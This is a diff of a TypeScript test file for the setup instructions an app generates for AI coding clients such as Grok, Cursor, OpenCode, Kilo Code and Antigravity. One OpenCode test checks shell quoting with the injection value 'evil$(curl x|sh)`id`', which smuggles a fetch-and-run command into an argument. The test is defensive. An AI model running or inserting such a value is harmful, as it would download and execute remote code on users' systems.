@@ -21,25 +21,46 @@ import {
   type ProxyStep,
   visibleClients,
 } from "./clients";
-import { SKILL_MARKETPLACE_CLIENTS } from "./skills-marketplace-clients";
+
+describe("shared Grok client connection", () => {
+  it("configures the native proxy route and session-correlated MCP instead of duplicating the placeholder", () => {
+    const candidates = CONNECT_CLIENTS.filter(
+      (client) => client.id === "grok-build",
+    );
+    expect(candidates).toHaveLength(1);
+    const client = candidates[0];
+    if (
+      client.proxy.kind !== "custom" ||
+      client.mcp.kind !== "custom" ||
+      !client.mcp.buildConfig
+    )
+      throw new Error("Grok configuration missing");
+    const proxy = client.proxy.build({
+      provider: "xai",
+      providerLabel: "xAI",
+      proxyName: "proxy",
+      url: "https://proxy.example/v1/xai/proxy",
+      tokenPlaceholder: "synthetic-key",
+      appName: "Test Platform",
+    });
+    expect(proxy.kind).toBe("snippet");
+    if (proxy.kind !== "snippet") throw new Error("Expected TOML");
+    expect(proxy.code).toContain(
+      'base_url = "https://proxy.example/v1/xai/proxy"',
+    );
+    expect(proxy.code).toContain('"X-Archestra-Agent-Id" = "grok-build"');
+    expect(proxy.code).not.toContain("{{session_id}}");
+    const mcp = client.mcp.buildConfig({
+      url: "https://proxy.example/v1/mcp/gateway",
+      token: "synthetic-token",
+      serverName: "gateway",
+    });
+    expect(mcp).toContain('"x-appa-session-id" = "{{session_id}}"');
+    expect(mcp).toContain('"Authorization" = "Bearer synthetic-token"');
+  });
+});
 
 describe("Cursor connection instructions", () => {
-  it("installs shared skills in Cursor's discovered skills folder", () => {
-    const client = SKILL_MARKETPLACE_CLIENTS.find(
-      (candidate) => candidate.id === "cursor",
-    );
-    if (!client) throw new Error("Missing Cursor marketplace instructions");
-    const steps = client.getInstallSteps({
-      cloneUrl: "https://example.test/skills/repo.git",
-      marketplaceName: "example-skills",
-    });
-    expect(steps[0].code).toBe(
-      "git clone 'https://example.test/skills/repo.git' \"$HOME/.cursor/skills/example-skills\"",
-    );
-    expect(steps[1].code).toContain("git -C");
-    expect(steps[1].body).toContain("Customize → Skills");
-  });
-
   it("enables the custom OpenAI key in the current Cursor settings flow", () => {
     const client = CONNECT_CLIENTS.find(
       (candidate) => candidate.id === "cursor",
@@ -305,30 +326,28 @@ describe("OpenCode connection client", () => {
     expect(commands[1]).toBe("opencode mcp auth 'evil$(curl x|sh)`id`'");
   });
 
-  it.each([
-    "anthropic",
-    "openai",
-    "gemini",
-    "groq",
-  ] as const)("routes only the selected credentialed provider when reviewing %s", (provider) => {
-    const config = jsonSnippet(proxySteps("opencode", { provider }));
-    const rootUrl = `http://localhost:9000/v1`;
-    const route = OPENCODE_PASSTHROUGH_PROVIDER_ROUTES.find(
-      (candidate) => candidate.provider === provider,
-    );
-    expect(route).toBeDefined();
-    if (!route) throw new Error(`Missing OpenCode route for ${provider}`);
-    expect(config.enabled_providers).toEqual([route.openCodeProviderId]);
-    expect(Object.keys(config.provider)).toEqual([route.openCodeProviderId]);
-    const entry = config.provider[route.openCodeProviderId];
-    expect(entry.options).toMatchObject({
-      baseURL: openCodePassthroughBaseUrl(rootUrl, route),
-      headers: { [EXTERNAL_AGENT_ID_HEADER]: OPENCODE_CLIENT_ID },
-    });
-    expect(entry).not.toHaveProperty("apiKey");
-    expect(entry).not.toHaveProperty("npm");
-    expect(entry).not.toHaveProperty("models");
-  });
+  it.each(["anthropic", "openai", "gemini", "groq"] as const)(
+    "routes only the selected credentialed provider when reviewing %s",
+    (provider) => {
+      const config = jsonSnippet(proxySteps("opencode", { provider }));
+      const rootUrl = `http://localhost:9000/v1`;
+      const route = OPENCODE_PASSTHROUGH_PROVIDER_ROUTES.find(
+        (candidate) => candidate.provider === provider,
+      );
+      expect(route).toBeDefined();
+      if (!route) throw new Error(`Missing OpenCode route for ${provider}`);
+      expect(config.enabled_providers).toEqual([route.openCodeProviderId]);
+      expect(Object.keys(config.provider)).toEqual([route.openCodeProviderId]);
+      const entry = config.provider[route.openCodeProviderId];
+      expect(entry.options).toMatchObject({
+        baseURL: openCodePassthroughBaseUrl(rootUrl, route),
+        headers: { [EXTERNAL_AGENT_ID_HEADER]: OPENCODE_CLIENT_ID },
+      });
+      expect(entry).not.toHaveProperty("apiKey");
+      expect(entry).not.toHaveProperty("npm");
+      expect(entry).not.toHaveProperty("models");
+    },
+  );
 
   it("keeps the supported provider list in sync with the routed catalog", () => {
     const client = CONNECT_CLIENTS.find(({ id }) => id === "opencode");
@@ -399,20 +418,6 @@ describe("Kilo Code connection client", () => {
     );
   });
 
-  it("clones shared skills into the folder Kilo Code loads them from", () => {
-    const client = SKILL_MARKETPLACE_CLIENTS.find(({ id }) => id === "kilo");
-    if (!client) throw new Error("Missing Kilo Code marketplace instructions");
-    const steps = client.getInstallSteps({
-      cloneUrl: "https://example.test/skills/repo.git",
-      marketplaceName: "example-skills",
-    });
-
-    expect(steps.map((step) => step.code)).toEqual([
-      'git clone https://example.test/skills/repo.git "$HOME/.config/kilo/skills/example-skills"',
-      'git -C "$HOME/.config/kilo/skills/example-skills" pull',
-    ]);
-  });
-
   it("brands proxy instructions with the deployment's app name", () => {
     const prose = proxySteps("kilo", { provider: "openai", appName: "Acme AI" })
       .map((step) => `${step.title} ${step.body ?? ""}`)
@@ -474,5 +479,25 @@ describe("Connect agent ordering", () => {
       ).map((c) => c.id),
     ).toEqual(["codex", "claude-code", "generic"]);
     expect(visibleClients([], ["codex"]).map((c) => c.id)).toEqual(["generic"]);
+  });
+});
+
+describe("Antigravity connection instructions", () => {
+  it("names the gateway in the form Antigravity reads", () => {
+    const client = CONNECT_CLIENTS.find(({ id }) => id === "antigravity");
+    if (client?.mcp.kind !== "custom" || !client.mcp.buildConfig)
+      throw new Error("Missing Antigravity instructions");
+    const url = "https://gateway.example/v1/mcp/gateway";
+    const config = (token: string | null = null) =>
+      JSON.parse(
+        client.mcp.kind === "custom" && client.mcp.buildConfig
+          ? client.mcp.buildConfig({ url, token, serverName: "gateway" })
+          : "",
+      ).mcpServers.gateway;
+    // `url` is the key of other clients: Antigravity has its own.
+    expect(config()).toEqual({ serverUrl: url });
+    expect(config("synthetic-token").headers.Authorization).toBe(
+      "Bearer synthetic-token",
+    );
   });
 });
